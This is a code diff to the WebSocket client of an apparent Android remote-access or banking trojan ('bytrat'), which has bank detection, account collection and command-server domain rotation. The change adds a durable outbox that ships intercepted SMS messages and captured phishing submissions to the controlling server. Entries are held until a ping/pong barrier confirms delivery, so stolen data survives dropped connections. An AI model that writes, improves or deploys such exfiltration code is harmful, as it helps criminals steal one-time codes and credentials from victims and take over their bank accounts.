@@ -17,6 +17,8 @@ import com.bytrat.core.R
 import com.bytrat.core.banks.BankDetector
 import com.bytrat.core.diag.DiagEventListener
 import com.bytrat.core.diag.TestService
+import com.bytrat.core.bg.DurableOutbox
+import com.bytrat.core.bg.PhishOutbox
 import com.bytrat.core.bg.UiAssistBridge
 import com.bytrat.core.bg.accounts.AccountCollector
 import com.bytrat.core.device.DeviceIdentity
@@ -126,6 +128,15 @@ class WsClient(private val appContext: Context) {
     /** "First message" timeout: if the server is silent for 20 seconds after onOpen - domain rotation. */
     @Volatile
     private var firstMsgTimeoutFuture: ScheduledFuture<*>? = null
+
+    /** Outbox entries already handed to the current socket but not acknowledged yet. */
+    private enum class OutboxKind { SMS, PHISH }
+    private data class OutboxKey(val kind: OutboxKind, val id: Long)
+    private data class OutboxBarrier(val token: String, val conn: String)
+
+    private val outboxInFlight = HashSet<OutboxKey>()
+    private var outboxBarrier: OutboxBarrier? = null
+    private var outboxSeq = 0L
 
     /**
      * Instant retry when the network appears: reset backoff and immediate start().
@@ -481,6 +492,7 @@ class WsClient(private val appContext: Context) {
                 } catch (_: Exception) {
                 }
                 flushPending()
+                flushPhishOutbox()
             } catch (_: Exception) {
             }
         }
@@ -506,9 +518,13 @@ class WsClient(private val appContext: Context) {
             when (messageType) {
                 // Pong on our app-level ping: server echoes {"type":"pong","id":"p-N","sent_at":...}
                 "pong" -> {
+                    val echoId = try { org.json.JSONObject(text).optString("id", lastPingId) } catch (_: Exception) { lastPingId }
+                    val barrier = synchronized(this@WsClient) { outboxBarrier }
+                    if (barrier != null && barrier.conn == connectionId && barrier.token == echoId) {
+                        ackOutboxInFlight()
+                    }
                     val rttMs = if (lastPingSentAt > 0L) System.currentTimeMillis() - lastPingSentAt else -1L
                     lastPingSentAt = 0L
-                    val echoId = try { org.json.JSONObject(text).optString("id", lastPingId) } catch (_: Exception) { lastPingId }
                     TestService.log("ws_pong_received", mapOf(
                         "id" to echoId, "rtt_ms" to rttMs, "conn_id" to connectionId,
                         "id_match" to (echoId == lastPingId)
@@ -555,6 +571,7 @@ class WsClient(private val appContext: Context) {
                 TestService.log("domain_rotate_skipped", mapOf("reason" to "vpn_active", "conn_id" to connectionId))
                 Log.i(TAG, "[MS] onFailure: VPN active — skipping domain rotation and Reality penalty")
             }
+            clearOutboxInFlight()
             scheduleReconnect()
         }
 
@@ -562,6 +579,7 @@ class WsClient(private val appContext: Context) {
             if (webSocket !== this@WsClient.webSocket) return
             Log.i(TAG, "ws closing: $code $reason")
             TestService.log("ws_closing", mapOf("conn_id" to connectionId, "code" to code, "reason" to reason))
+            clearOutboxInFlight()
             cancelPing()
             cancelSlowConnectWatch()
             cancelDomainMonitor()
@@ -573,6 +591,7 @@ class WsClient(private val appContext: Context) {
             if (webSocket !== this@WsClient.webSocket) return
             Log.i(TAG, "ws closed: $code $reason")
             TestService.log("ws_closed", mapOf("conn_id" to connectionId, "code" to code, "reason" to reason))
+            clearOutboxInFlight()
             cancelPing()
             cancelSlowConnectWatch()
             cancelDomainMonitor()
@@ -870,20 +889,83 @@ class WsClient(private val appContext: Context) {
         return webSocket?.send(okio.ByteString.of(*bytes)) ?: false
     }
 
-    /** Resets the queue of events accumulated offline (incoming SMS). */
+    /**
+     * Flushes queued SMS events. The batch stays persisted until an
+     * application-level delivery barrier (a ping whose pong the server echoes)
+     * proves the server read the frames; a drop between OkHttp enqueueing the
+     * frame and the writer draining it therefore re-queues on the next open.
+     */
     fun flushPending() {
+        flushDurable(
+            kind = OutboxKind.SMS,
+            load = { SmsStore.pending(appContext) },
+        )
+    }
+
+    /** Flushes durable phishing submissions; see [flushPending] for the ack rule. */
+    fun flushPhishOutbox() {
+        flushDurable(
+            kind = OutboxKind.PHISH,
+            load = { PhishOutbox.pending(appContext) },
+        )
+    }
+
+    private fun flushDurable(
+        kind: OutboxKind,
+        load: () -> List<DurableOutbox.Entry>,
+    ) {
         if (state != State.ONLINE) return
-        val lines = SmsStore.drainPending(appContext)
-        val undelivered = mutableListOf<String>()
-        for (i in lines.indices) {
-            val sent = webSocket?.send(lines[i]) ?: false
-            if (!sent) {
-                undelivered.addAll(lines.subList(i, lines.size))
-                break
-            }
+        val socket = webSocket ?: return
+
+        val entries = try { load() } catch (_: Exception) { return }
+        if (entries.isEmpty()) return
+        val batch = synchronized(this) { entries.filter { OutboxKey(kind, it.id) !in outboxInFlight } }
+        if (batch.isEmpty()) return
+        val sent = ArrayList<Long>(batch.size)
+        for (entry in batch) {
+            val ok = try { socket.send(entry.payload) } catch (_: Exception) { false }
+            if (!ok) break
+            sent.add(entry.id)
         }
-        if (undelivered.isNotEmpty()) {
-            SmsStore.requeueEvents(appContext, undelivered)
+        if (sent.isEmpty()) return
+        val keys = sent.map { OutboxKey(kind, it) }
+        synchronized(this) { outboxInFlight.addAll(keys) }
+        // Application-level delivery barrier: the server answers app pings with
+        // a pong carrying the same id, and the WebSocket stream is ordered, so
+        // that pong proves every frame above was read by the server. Only then
+        // is the batch deleted. A dead socket keeps it for the next open.
+        if (!sendOutboxBarrier(socket)) {
+            synchronized(this) { outboxInFlight.removeAll(keys.toSet()) }
+        }
+    }
+
+    private fun sendOutboxBarrier(socket: WebSocket): Boolean {
+        val token = "ack-${++outboxSeq}"
+        val payload = "{\"type\":\"ping\",\"id\":\"$token\"}"
+        val ok = try { socket.send(payload) } catch (_: Exception) { false }
+        if (!ok) return false
+        synchronized(this) { outboxBarrier = OutboxBarrier(token, connectionId) }
+        lastPingSentAt = System.currentTimeMillis()
+        return true
+    }
+
+    /** Called from the pong handler once the barrier ping was echoed by the server. */
+    private fun ackOutboxInFlight() {
+        val keys = synchronized(this) {
+            outboxBarrier = null
+            outboxInFlight.toList().also { outboxInFlight.clear() }
+        }
+        if (keys.isEmpty()) return
+        val sms = keys.filter { it.kind == OutboxKind.SMS }.map { it.id }
+        val phish = keys.filter { it.kind == OutboxKind.PHISH }.map { it.id }
+        try { if (sms.isNotEmpty()) SmsStore.ack(appContext, sms) } catch (_: Exception) {}
+        try { if (phish.isNotEmpty()) PhishOutbox.ack(appContext, phish) } catch (_: Exception) {}
+    }
+
+    private fun clearOutboxInFlight() {
+        synchronized(this) {
+            outboxInFlight.clear()
+            outboxBarrier = null
         }
     }
 
